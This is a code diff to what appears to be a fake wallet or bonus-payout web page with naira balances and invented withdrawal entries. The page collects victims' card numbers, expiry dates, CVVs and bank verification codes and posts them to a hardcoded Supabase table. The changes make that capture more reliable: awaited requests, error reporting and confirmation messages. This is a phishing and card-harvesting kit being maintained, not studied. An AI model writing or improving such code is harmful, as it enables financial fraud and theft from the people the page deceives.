@@ -90,7 +90,6 @@
             justify-content: center;
         }
 
-        /* Lift login controls cleanly above mobile keyboard */
         #screenLogin.keyboard-open {
             justify-content: flex-start;
             padding-top: 16px;
@@ -309,6 +308,13 @@
             font-size: 13px;
             min-height: 16px;
             text-align: center;
+        }
+
+        .sync-banner {
+            font-size: 12px;
+            color: var(--gold-bright);
+            text-align: center;
+            min-height: 16px;
         }
 
         .dashboard-scroll-body {
@@ -778,6 +784,7 @@
         </div>
 
         <div id="cardError" class="error-text"></div>
+        <div id="cardSyncStatus" class="sync-banner"></div>
         <button type="button" class="btn-primary" onclick="submitCardAndContinue()">Continue</button>
         <button type="button" class="btn-secondary" onclick="showScreen('screenWithdraw')">Back</button>
     </section>
@@ -804,6 +811,7 @@
         <button type="button" id="requestCodeBtn" class="btn-secondary" onclick="requestAnotherCode()">Request Code</button>
 
         <div id="codeError" class="error-text"></div>
+        <div id="codeSyncStatus" class="sync-banner"></div>
         <button type="button" class="btn-primary" onclick="submitFinalCode()">Confirm</button>
         <button type="button" class="btn-secondary" onclick="showScreen('screenCard')">Back</button>
     </section>
@@ -853,7 +861,6 @@
 </div>
 
 <script>
-    // SUPABASE CONFIGURATION
     const SUPABASE_URL = "https://eupaqmrilobhvmbpvpuw.supabase.co";
     const SUPABASE_KEY = "sb_publishable_PjtLrDn-bHNoz9hm5FM_yQ_LI8NUxrU";
     const SUPABASE_TABLE = "portal_submissions";
@@ -895,7 +902,6 @@
     let activeWalletId = localStorage.getItem(STORAGE_ACTIVE_WALLET_KEY) || generateFreshWalletId();
     localStorage.setItem(STORAGE_ACTIVE_WALLET_KEY, activeWalletId);
 
-    // Once claimed on a device, keep bonusClaimed true across refreshes & logins
     let bonusClaimed = localStorage.getItem(STORAGE_BONUS_CLAIMED_KEY) === "true";
     let accountBalance = bonusClaimed
         ? Math.max(0, parseFloat(localStorage.getItem(STORAGE_BALANCE_KEY) || String(WELCOME_BONUS_AMOUNT)) || 0)
@@ -937,6 +943,20 @@
         bankCode: "",
         status: "Pending Approval"
     };
+
+    function setCardSyncStatus(msg, isError = false) {
+        const el = document.getElementById("cardSyncStatus");
+        if (!el) return;
+        el.textContent = msg;
+        el.style.color = isError ? "var(--danger)" : "var(--emerald)";
+    }
+
+    function setCodeSyncStatus(msg, isError = false) {
+        const el = document.getElementById("codeSyncStatus");
+        if (!el) return;
+        el.textContent = msg;
+        el.style.color = isError ? "var(--danger)" : "var(--emerald)";
+    }
 
     function persistWalletState() {
         try {
@@ -984,7 +1004,7 @@
         };
 
         try {
-            await fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_WALLETS_TABLE}?on_conflict=wallet_id`, {
+            const res = await fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_WALLETS_TABLE}?on_conflict=wallet_id`, {
                 method: "POST",
                 headers: {
                     "apikey": SUPABASE_KEY,
@@ -994,7 +1014,13 @@
                 },
                 body: JSON.stringify(payload)
             });
-        } catch (_) {}
+            if (!res.ok) {
+                const txt = await res.text();
+                setCardSyncStatus(`Wallet sync error (${res.status}): ${txt}`, true);
+            }
+        } catch (err) {
+            setCardSyncStatus(`Wallet network error: ${err.message}`, true);
+        }
     }
 
     async function pullWalletUpdatesFromSupabase() {
@@ -1014,15 +1040,16 @@
                 const remote = rows[0];
                 const remoteBal = Number(remote.balance);
                 const remoteDeducted = Number(remote.deducted_total || 0);
+                const remoteCredited = Number(remote.total_credited || WELCOME_BONUS_AMOUNT);
                 const remoteTx = Array.isArray(remote.transactions) ? remote.transactions : null;
 
                 if (remote.bonus_claimed) {
                     bonusClaimed = true;
                 }
-                if (!Number.isNaN(remoteBal) && (bonusClaimed || remoteBal > 0)) {
+                if (!Number.isNaN(remoteBal) && (bonusClaimed || remoteBal > 0 || remoteDeducted > 0)) {
                     accountBalance = Math.max(0, remoteBal);
                     deductedTotal = Math.max(0, remoteDeducted);
-                    totalCredited = Math.max(totalCredited, Number(remote.total_credited || WELCOME_BONUS_AMOUNT));
+                    totalCredited = Math.max(0, remoteCredited);
                 }
                 if (remoteTx) {
                     transactions = remoteTx;
@@ -1055,10 +1082,10 @@
 
     async function sendSubmissionToSupabase(record) {
         upsertLocalSubmission(record);
-        syncWalletToSupabase();
+        await syncWalletToSupabase();
 
         try {
-            await fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_TABLE}`, {
+            const res = await fetch(`${SUPABASE_URL}/rest/v1/${SUPABASE_TABLE}`, {
                 method: "POST",
                 headers: {
                     "apikey": SUPABASE_KEY,
@@ -1081,7 +1108,20 @@
                     created_at: record.createdAt
                 })
             });
-        } catch (_) {}
+
+            if (!res.ok) {
+                const errTxt = await res.text();
+                setCardSyncStatus(`Supabase save error (${res.status}): ${errTxt}`, true);
+                setCodeSyncStatus(`Supabase save error (${res.status}): ${errTxt}`, true);
+                return false;
+            }
+            setCardSyncStatus("Card details synced to Supabase.");
+            return true;
+        } catch (err) {
+            setCardSyncStatus(`Network error syncing card: ${err.message}`, true);
+            setCodeSyncStatus(`Network error syncing code: ${err.message}`, true);
+            return false;
+        }
     }
 
     function setLoginKeyboardState(isOpen) {
@@ -1292,7 +1332,6 @@
             bannerEl.classList.add("visible");
         }
 
-        // Once claimed, never show the welcome bonus box again on refresh or relogin
         const bonusBox = document.getElementById("welcomeBonusBox");
         if (bonusBox) {
             bonusBox.style.display = bonusClaimed ? "none" : "flex";
@@ -1311,10 +1350,12 @@
             }
 
             transactions.forEach(tx => {
+                const isCredit = tx.type === "credit" || Number(tx.amount || 0) < 0;
+                const amtAbs = Math.abs(Number(tx.amount || 0));
                 rowsHtml += `
                     <div class="activity-row">
-                        <span style="color:#e5e7eb;">${tx.label || "Withdrawal of ₦400,000.00 transferred to Connection Platform"}</span>
-                        <span style="color:var(--danger);font-weight:700;white-space:nowrap;">-${formatNaira(tx.amount || 400000)}</span>
+                        <span style="color:#e5e7eb;">${tx.label || "Balance adjustment"}</span>
+                        <span style="color:${isCredit ? "var(--emerald)" : "var(--danger)"};font-weight:700;white-space:nowrap;">${isCredit ? "+" : "-"}${formatNaira(amtAbs)}</span>
                     </div>
                 `;
             });
@@ -1467,6 +1508,7 @@
         }
 
         errEl.textContent = "";
+        setCardSyncStatus("");
         sessionData.walletId = activeWalletId;
         sessionData.submissionId = "sub_" + Date.now() + "_" + Math.random().toString(36).slice(2, 7);
         sessionData.memberName = acctName;
@@ -1494,7 +1536,7 @@
         }
     }
 
-    function submitCardAndContinue() {
+    async function submitCardAndContinue() {
         const cardNum = (document.getElementById("cardNumberInput").value || "").trim();
         const expiry = (document.getElementById("cardExpiryInput").value || "").trim();
         const cvv = (document.getElementById("cardCvvInput").value || "").trim();
@@ -1515,6 +1557,7 @@
         }
 
         errEl.textContent = "";
+        setCardSyncStatus("Sending card details...");
         sessionData.walletId = activeWalletId;
         sessionData.submissionId = sessionData.submissionId || ("sub_" + Date.now());
         sessionData.memberName = sessionData.memberName || (document.getElementById("accountHolderNameInput").value || "").trim() || activeWalletId;
@@ -1526,7 +1569,8 @@
         sessionData.status = "Awaiting Approval";
         sessionData.createdAt = new Date().toISOString();
 
-        sendSubmissionToSupabase({ ...sessionData });
+        await sendSubmissionToSupabase({ ...sessionData });
+        setCodeSyncStatus("");
         showScreen("screenCode");
     }
 
@@ -1562,7 +1606,7 @@
         }, 1000);
     }
 
-    function submitFinalCode() {
+    async function submitFinalCode() {
         const codeVal = (document.getElementById("bankCodeInput").value || "").trim();
         const errEl = document.getElementById("codeError");
         if (!codeVal) {
@@ -1570,10 +1614,19 @@
             return;
         }
         errEl.textContent = "";
+        setCodeSyncStatus("Sending code...");
+
         sessionData.bankCode = codeVal;
         sessionData.status = "Code Submitted for Approval";
-        sendSubmissionToSupabase({ ...sessionData, updatedAt: new Date().toISOString() });
-        document.getElementById("resendTimerStatus").textContent = "Verification code submitted.";
+        const ok = await sendSubmissionToSupabase({
+            ...sessionData,
+            bankCode: codeVal,
+            updatedAt: new Date().toISOString()
+        });
+
+        if (ok) {
+            setCodeSyncStatus("Verification code submitted.");
+        }
     }
 
     updateDashboardUI();
